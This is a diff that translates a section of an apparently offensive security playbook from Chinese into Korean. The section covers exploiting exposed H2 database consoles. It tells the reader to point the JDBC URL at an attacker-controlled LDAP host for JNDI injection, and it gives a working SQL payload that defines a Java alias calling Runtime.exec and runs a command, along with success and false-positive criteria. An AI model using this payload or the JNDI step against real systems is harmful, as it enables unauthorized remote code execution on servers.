@@ -205,21 +205,21 @@ GraphQL variables   SOAP/XML elements     JSON values
 
 ### H2 Console：JDBC URL / CREATE ALIAS
 
-认：Spring Boot 或管理台出现 `/h2-console`；登录表能填 JDBC URL；`web-allow-others` 开了（外网能打开）。**没看到这个页不要找。**
+확인: Spring Boot 또는 관리 콘솔에 `/h2-console`이 나타남; 로그인 폼에 JDBC URL을 입력할 수 있음; `web-allow-others`가 켜져 있음(외부망에서 열 수 있음). **이 페이지가 보이지 않으면 찾지 마세요.**
 
-打：
+공격:
 
-1. JDBC URL 填 `ldap://协作域/Exploit` 或 `javax.naming.InitialContext`（BeanFactory + EL，JDK ≥ 8u191 常用）。LDAP 侧用上面 §3 的 `javaClassName=javax.el.ELProcessor` + `BeanFactory`。
-2. 能进 SQL 页再打：
+1. JDBC URL에 `ldap://협업도메인/Exploit` 또는 `javax.naming.InitialContext`를 입력합니다(BeanFactory + EL, JDK ≥ 8u191에서 흔히 사용). LDAP 쪽은 위 §3의 `javaClassName=javax.el.ELProcessor` + `BeanFactory`를 사용합니다.
+2. SQL 페이지에 들어갈 수 있으면 그때 공격합니다:
 
 ```sql
 CREATE ALIAS EXEC AS 'String shellexec(String cmd) throws java.io.IOException { Runtime.getRuntime().exec(cmd); return "ok"; }';
 CALL EXEC('id');
 ```
 
-算成：命令跑起来（DNS 打到 JNDI 只算确认 lookup，还要跟到 exec 或 gadget）。只打开了控制台、连不上库 → 没成。
+성공으로 침: 명령이 실행됨(DNS가 JNDI에 도달한 것만은 lookup 확인일 뿐이고, exec 또는 gadget까지 이어져야 함). 콘솔만 열렸고 DB에 연결되지 않음 → 실패.
 
-假点：只本机 `localhost` 能开；JDBC URL 写死、改不了；`CREATE ALIAS` 被禁。这枪偏窄，**不进短表**；见了再打开本段。
+가짜 포인트: 로컬 `localhost`에서만 열림; JDBC URL이 하드코딩되어 변경 불가; `CREATE ALIAS`가 금지됨. 이 공격은 범위가 좁아 **짧은 표에는 넣지 않음**; 보이면 이 절을 다시 여세요.
 
 ---
 
